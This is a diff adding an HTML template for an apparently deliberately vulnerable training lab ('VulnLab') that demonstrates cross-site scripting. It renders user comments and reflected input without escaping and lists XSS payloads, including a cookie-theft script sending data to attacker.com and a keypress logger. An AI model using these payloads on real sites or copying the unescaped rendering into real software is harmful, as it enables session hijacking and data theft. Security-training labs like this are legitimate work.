@@ -1,0 +1,54 @@
+{% extends "vulnerable/base.html" %}
+{% block title %}Comments — VulnLab{% endblock %}
+{% block content %}
+<div style="margin:2rem 0 1.5rem">
+  <div style="color:var(--dim);font-size:.75rem;letter-spacing:.15em;margin-bottom:.5rem">// VULNERABILITY MODULE 02</div>
+  <h1>COMMENTS</h1><span class="vuln-badge">CROSS-SITE SCRIPTING (XSS)</span>
+</div>
+{% if reflected %}
+<div class="alert alert-amber">
+  <strong>Reflected input (raw HTML):</strong>
+  {{ reflected | safe }}
+</div>
+{% endif %}
+<div class="grid-2" style="margin-bottom:1.5rem">
+  <div class="card">
+    <div class="card-header"><div class="dot dot-red"></div><div class="dot dot-amber"></div><div class="dot dot-green"></div><span class="card-title">POST /comment — stored XSS</span></div>
+    <div class="card-body">
+      <form method="POST" action="/comment">
+        <div class="form-group"><label>AUTHOR</label><input type="text" name="author" value="hacker"></div>
+        <div class="form-group"><label>COMMENT</label><textarea name="text" rows="3" placeholder="Try: &lt;script&gt;alert(document.cookie)&lt;/script&gt;"></textarea></div>
+        <button type="submit" class="btn btn-red">POST COMMENT</button>
+      </form>
+    </div>
+  </div>
+  <div class="card">
+    <div class="card-header"><span class="card-title">XSS payloads</span></div>
+    <div class="card-body">
+      <div class="code-block red"># Alert box (basic proof)
+&lt;script&gt;alert(document.cookie)&lt;/script&gt;
+
+# Cookie theft
+&lt;script&gt;fetch('http://attacker.com/steal?c='
+  +encodeURIComponent(document.cookie))&lt;/script&gt;
+
+# Reflected XSS via URL
+/comment?msg=&lt;img src=x onerror=alert(1)&gt;
+
+# Keylogger
+&lt;script&gt;document.onkeypress=e=&gt;fetch('/log?k='+e.key)&lt;/script&gt;</div>
+    </div>
+  </div>
+</div>
+<div class="card">
+  <div class="card-header"><div class="dot dot-red"></div><span class="card-title">Stored comments (rendered as raw HTML — no escaping!)</span></div>
+  <div class="card-body">
+    {% for c in comments %}
+    <div style="padding:.75rem;border-bottom:1px solid var(--border);display:flex;gap:1rem;align-items:flex-start">
+      <span style="color:var(--blue);min-width:6rem">{{ c.author }}</span>
+      <span>{{ c.text | safe }}</span>
+    </div>
+    {% endfor %}
+  </div>
+</div>
+{% endblock %}
